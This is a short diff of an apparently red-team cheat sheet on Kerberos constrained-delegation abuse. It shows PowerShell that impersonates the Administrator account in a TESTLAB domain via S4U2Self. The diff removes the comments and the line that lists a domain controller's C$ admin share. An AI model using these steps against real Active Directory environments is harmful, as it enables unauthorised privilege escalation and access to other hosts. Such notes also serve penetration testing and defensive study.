@@ -7,19 +7,9 @@
 
 ### Use constrained delegation
 
-`# load the necessary assembly`
 `$Null = [Reflection.Assembly]::LoadWithPartialName('System.IdentityModel')`
- 
-`# execute S4U2Self w/ WindowsIdentity to request a forwardable TGS for the specified user`
 `$Ident = New-Object System.Security.Principal.WindowsIdentity @('Administrator@TESTLAB.LOCAL')`
- 
-`# actually impersonate the next context`
 `$Context = $Ident.Impersonate()`
- 
-`# implicitly invoke S4U2Proxy with the specified action`
-`ls \\PRIMARY.TESTLAB.LOCAL\C$`
- 
-`# undo the impersonation context`
 `$Context.Undo()`
 
 ### Upload to another host via meterpreter:
